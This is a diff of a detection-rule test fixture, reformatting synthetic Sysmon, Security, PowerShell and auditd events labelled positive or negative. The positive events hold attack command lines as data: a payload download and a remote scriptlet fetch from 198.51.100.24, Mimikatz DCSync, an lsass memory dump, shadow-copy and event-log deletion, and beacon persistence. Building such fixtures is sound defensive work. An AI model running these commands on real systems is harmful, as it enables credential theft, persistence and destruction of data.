     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
-      TargetObject: HKLM\SYSTEM\CurrentControlSet\Control\Print\Environments\Windows x64\Drivers\Version-3\XPS\InfPath
+      TargetObject: HKLM\SYSTEM\CurrentControlSet\Control\Print\Environments\Windows
+        x64\Drivers\Version-3\XPS\InfPath
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5688.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Control Panel\Desktop\SCRNSAVE.EXE
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2473,7 +3092,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Control Panel\Desktop\Wallpaper
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2481,7 +3100,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\cmd.exe
       CommandLine: cmd.exe /c ftype txtfile=C:\Users\Public\beacon.exe "%1"
@@ -2490,7 +3109,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\cmd.exe
       CommandLine: cmd.exe /c assoc .txt
@@ -2499,7 +3118,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '11'
+    EventID: "11"
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       TargetFilename: C:\Users\alice\Documents\WindowsPowerShell\Microsoft.PowerShell_profile.ps1
@@ -2508,7 +3127,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '11'
+    EventID: "11"
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       TargetFilename: C:\Users\alice\Documents\reports\audit_summary.ps1
@@ -2517,7 +3136,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\net.exe
       CommandLine: net.exe user svc_backup P@ssw0rd123! /add /domain
@@ -2526,7 +3145,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\net.exe
       CommandLine: net.exe user administrator /domain
@@ -2535,7 +3154,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
       Image: C:\Windows\System32\cmd.exe
@@ -2545,7 +3164,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\services.exe
       Image: C:\Windows\System32\inetsrv\w3wp.exe
@@ -2555,7 +3174,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\mmc.exe
       ParentCommandLine: C:\Windows\System32\mmc.exe -Embedding
@@ -2566,7 +3185,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\explorer.exe
       ParentCommandLine: C:\Windows\explorer.exe
@@ -2579,36 +3198,41 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.040:405): argc=3 a0="sh" a1="-c" a2="echo ''/tmp/.beacon &'' >> /home/deploy/.bashrc"'
+    log: "type=EXECVE msg=audit(1800000000.040:405): argc=3 a0=\"sh\" a1=\"-c\"
+      a2=\"echo '/tmp/.beacon &' >> /home/deploy/.bashrc\""
   phase3.5694.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.041:406): argc=2 a0="cat" a1="/etc/profile"'
+    log: 'type=EXECVE msg=audit(1800000000.041:406): argc=2 a0="cat"
+      a1="/etc/profile"'
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5695.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: '$k = Add-Type -MemberDefinition "[DllImport(\"kernel32.dll\")] public static extern IntPtr VirtualAlloc(IntPtr a, uint s, uint t, uint p);" -Name Win32 -PassThru'
+      ScriptBlockText: $k = Add-Type -MemberDefinition "[DllImport(\"kernel32.dll\")]
+        public static extern IntPtr VirtualAlloc(IntPtr a, uint s, uint t, uint
+        p);" -Name Win32 -PassThru
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5695.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-Service | Where-Object { $_.Status -eq "Running" } | Select-Object Name'
+      ScriptBlockText: Get-Service | Where-Object { $_.Status -eq "Running" } |
+        Select-Object Name
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5696.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\rundll32.exe
       ImageLoaded: C:\Windows\assembly\NativeImages_v4.0.30319_64\System.Management.Automation\System.Management.Automation.ni.dll
@@ -2617,7 +3241,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       ImageLoaded: C:\Windows\assembly\NativeImages_v4.0.30319_64\System.Management.Automation\System.Management.Automation.ni.dll
@@ -2626,7 +3250,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '8'
+    EventID: "8"
     EventData:
       SourceImage: C:\Users\Public\loader.exe
       TargetImage: C:\Windows\System32\notepad.exe
@@ -2635,7 +3259,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '8'
+    EventID: "8"
     EventData:
       SourceImage: C:\Windows\System32\svchost.exe
       TargetImage: C:\Windows\System32\rundll32.exe
@@ -2644,27 +3268,27 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '10'
+    EventID: "10"
     EventData:
       SourceImage: C:\Users\Public\token_steal.exe
       TargetImage: C:\Windows\System32\winlogon.exe
-      GrantedAccess: '0x1F0FFF'
+      GrantedAccess: "0x1F0FFF"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5698.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '10'
+    EventID: "10"
     EventData:
       SourceImage: C:\Windows\System32\svchost.exe
       TargetImage: C:\Windows\System32\winlogon.exe
-      GrantedAccess: '0x1000'
+      GrantedAccess: "0x1000"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5699.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\lsass.exe
       ImageLoaded: C:\ProgramData\evil_lsa_driver.dll
@@ -2673,7 +3297,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\lsass.exe
       ImageLoaded: C:\Windows\System32\kerberos.dll
@@ -2682,7 +3306,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\W32Time\TimeProviders\EvilTime\DllName
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2690,7 +3314,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\W32Time\Parameters\Type
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2698,7 +3322,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\TermService\Parameters\ServiceDll
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2706,7 +3330,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\TermService\Parameters\Certificate
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2714,7 +3338,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Notification Packages
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2722,7 +3346,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\LimitBlankPasswordUse
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2730,7 +3354,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Environment\COR_PROFILER_PATH
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2738,7 +3362,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Environment\TEMP
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2746,15 +3370,16 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
-      TargetObject: HKLM\SOFTWARE\Microsoft\Cryptography\OID\EncodingType 0\CryptSIPDllVerifyIndirectData\{C689AAB8-8E78-11D0-8C47-00C04FC295EE}\Dll
+      TargetObject: HKLM\SOFTWARE\Microsoft\Cryptography\OID\EncodingType
+        0\CryptSIPDllVerifyIndirectData\{C689AAB8-8E78-11D0-8C47-00C04FC295EE}\Dll
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5704.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SOFTWARE\Microsoft\Cryptography\MachineGuid
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2762,7 +3387,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Microsoft\Office test\Special\Perf\Default
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2770,7 +3395,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Microsoft\Office\16.0\Common\General\FirstRun
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2778,7 +3403,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Microsoft\Office\16.0\Outlook\Today\URL
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2786,7 +3411,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Microsoft\Office\16.0\Outlook\Preferences\SaveSent
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2794,7 +3419,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\mavinject.exe
       CommandLine: mavinject.exe 1337 /INJECTRUNNING C:\Users\Public\beacon.dll
@@ -2803,7 +3428,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\mavinject.exe
       CommandLine: mavinject.exe /?
@@ -2812,7 +3437,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\bcdedit.exe
       CommandLine: bcdedit.exe /set {current} safeboot network
@@ -2821,7 +3446,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\bcdedit.exe
       CommandLine: bcdedit.exe /enum
@@ -2830,7 +3455,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: Set-PSReadlineOption -HistorySaveStyle SaveNothing
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2838,7 +3463,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: Get-PSReadlineOption
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2848,19 +3473,21 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.050:410): argc=3 a0="sh" a1="-c" a2="SSH_AUTH_SOCK=/tmp/ssh-XYZ123/agent.999 ssh-add -l"'
+    log: 'type=EXECVE msg=audit(1800000000.050:410): argc=3 a0="sh" a1="-c"
+      a2="SSH_AUTH_SOCK=/tmp/ssh-XYZ123/agent.999 ssh-add -l"'
   phase3.5710.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.051:411): argc=2 a0="ssh-keygen" a1="-lf /etc/ssh/ssh_host_ed25519_key.pub"'
+    log: 'type=EXECVE msg=audit(1800000000.051:411): argc=2 a0="ssh-keygen" a1="-lf
+      /etc/ssh/ssh_host_ed25519_key.pub"'
   phase3.5711.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Users\Public\Inveigh.exe
       CommandLine: Inveigh.exe -LLMNR Y -NBNS Y
@@ -2869,7 +3496,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\ipconfig.exe
       CommandLine: ipconfig.exe /displaydns
@@ -2878,7 +3505,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Users\Public\Rubeus.exe
       CommandLine: Rubeus.exe asreproast /format:hashcat
@@ -2887,7 +3514,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\klist.exe
       CommandLine: klist.exe tickets
@@ -2896,17 +3523,18 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\wscript.exe
       Image: C:\Windows\System32\reg.exe
-      CommandLine: reg.exe add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /d C:\Users\Public\beacon.exe /f
+      CommandLine: reg.exe add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v
+        Updater /d C:\Users\Public\beacon.exe /f
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5713.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\services.exe
       Image: C:\Windows\System32\reg.exe
@@ -2916,27 +3544,29 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\wscript.exe
       Image: C:\Windows\System32\schtasks.exe
-      CommandLine: schtasks.exe /create /tn HealthCheck /tr C:\Users\Public\beacon.exe /sc onlogon
+      CommandLine: schtasks.exe /create /tn HealthCheck /tr C:\Users\Public\beacon.exe
+        /sc onlogon
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5714.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\svchost.exe
       Image: C:\Windows\System32\schtasks.exe
-      CommandLine: 'schtasks.exe /create /tn CorpBackup /tr "C:\Program Files\Backup\agent.exe" /sc daily'
+      CommandLine: schtasks.exe /create /tn CorpBackup /tr "C:\Program
+        Files\Backup\agent.exe" /sc daily
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5715.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       Image: C:\Windows\System32\mstsc.exe
@@ -2946,7 +3576,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\explorer.exe
       Image: C:\Windows\System32\mstsc.exe
@@ -2956,7 +3586,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Classes\ms-settings\Shell\Open\command\(Default)
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2964,7 +3594,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Classes\.txt\(Default)
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -2972,7 +3602,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\svchost.exe
       ImageLoaded: C:\Users\Public\version.dll
@@ -2981,7 +3611,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '7'
+    EventID: "7"
     EventData:
       Image: C:\Windows\System32\svchost.exe
       ImageLoaded: C:\Windows\System32\kernel32.dll
@@ -2990,87 +3620,92 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: '[MiniDumpWriteDump]::Invoke($lsass.Handle, $lsass.Id, $fs.SafeFileHandle, 2)'
+      ScriptBlockText: "[MiniDumpWriteDump]::Invoke($lsass.Handle, $lsass.Id,
+        $fs.SafeFileHandle, 2)"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5718.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-Process lsass | Select-Object Name, Id'
+      ScriptBlockText: Get-Process lsass | Select-Object Name, Id
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5719.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: '(Get-WmiObject Win32_ShadowCopy).Delete()'
+      ScriptBlockText: (Get-WmiObject Win32_ShadowCopy).Delete()
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5719.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-WmiObject Win32_ShadowCopy | Select-Object ID, InstallDate'
+      ScriptBlockText: Get-WmiObject Win32_ShadowCopy | Select-Object ID, InstallDate
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5720.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Remove-EventLog -LogName Security'
+      ScriptBlockText: Remove-EventLog -LogName Security
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5720.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-EventLog -LogName System -Newest 10'
+      ScriptBlockText: Get-EventLog -LogName System -Newest 10
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5721.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Invoke-Mimikatz -Command "lsadump::dcsync /domain:corp.local /user:krbtgt"'
+      ScriptBlockText: Invoke-Mimikatz -Command "lsadump::dcsync /domain:corp.local
+        /user:krbtgt"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5721.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-ADDomainController -Discover'
+      ScriptBlockText: Get-ADDomainController -Discover
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5722.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: '$com = [Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application", "10.10.10.50")); $com.Document.ActiveView.ExecuteShellCommand("cmd.exe", $null, "/c whoami", "7")'
+      ScriptBlockText: $com =
+        [Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application",
+        "10.10.10.50")); $com.Document.ActiveView.ExecuteShellCommand("cmd.exe",
+        $null, "/c whoami", "7")
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5722.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-CimInstance Win32_OperatingSystem | Select-Object Caption'
+      ScriptBlockText: Get-CimInstance Win32_OperatingSystem | Select-Object Caption
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5723.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\System32\wbem\wmiprvse.exe
       Image: C:\Windows\System32\cmd.exe
@@ -3080,7 +3715,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\explorer.exe
       Image: C:\Windows\System32\wbem\WMIC.exe
@@ -3090,23 +3725,25 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: '(New-Object Net.WebClient).DownloadFile("http://198.51.100.24/payload.exe", "C:\Users\Public\payload.exe")'
+      ScriptBlockText: (New-Object
+        Net.WebClient).DownloadFile("http://198.51.100.24/payload.exe",
+        "C:\Users\Public\payload.exe")
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5724.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-ChildItem C:\Users\Public\'
+      ScriptBlockText: Get-ChildItem C:\Users\Public\
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5725.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\EvilSvc\ImagePath
       Details: C:\Users\Public\svc.exe
@@ -3115,7 +3752,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKLM\SYSTEM\CurrentControlSet\Services\W32Time\ImagePath
       Details: C:\Windows\System32\svchost.exe -k LocalService
@@ -3124,23 +3761,24 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Register-ScheduledTask -TaskName "Updater" -Action (New-ScheduledTaskAction -Execute "C:\Users\Public\beacon.exe")'
+      ScriptBlockText: Register-ScheduledTask -TaskName "Updater" -Action
+        (New-ScheduledTaskAction -Execute "C:\Users\Public\beacon.exe")
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5726.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
-      ScriptBlockText: 'Get-ScheduledTask | Where-Object { $_.State -eq "Ready" }'
+      ScriptBlockText: Get-ScheduledTask | Where-Object { $_.State -eq "Ready" }
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5727.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\rundll32.exe
       CommandLine: rundll32.exe C:\Users\Public\beacon.dll,#1
@@ -3149,7 +3787,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\rundll32.exe
       CommandLine: rundll32.exe shell32.dll,Control_RunDLL
@@ -3158,7 +3796,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
       Image: C:\Windows\System32\wscript.exe
@@ -3168,7 +3806,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\explorer.exe
       Image: C:\Windows\System32\cscript.exe
@@ -3178,7 +3816,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\mshta.exe
       CommandLine: mshta.exe javascript:a=GetObject("script:http://198.51.100.24/s.sct")
@@ -3187,7 +3825,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\mshta.exe
       CommandLine: mshta.exe C:\Windows\System32\mshta.exe
@@ -3196,7 +3834,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
       Image: C:\Windows\System32\cmd.exe
@@ -3206,7 +3844,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: C:\Windows\explorer.exe
       Image: C:\Windows\System32\cmd.exe
@@ -3216,7 +3854,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       CommandLine: powershell.exe -Version 2 -NoProfile -Command whoami
@@ -3225,7 +3863,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
       CommandLine: powershell.exe -NoProfile -Command Get-Date
@@ -3234,7 +3872,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Users\Public\Certify.exe
       CommandLine: Certify.exe find /vulnerable
@@ -3243,7 +3881,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: C:\Windows\System32\certutil.exe
       CommandLine: certutil.exe -store My
@@ -3252,7 +3890,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
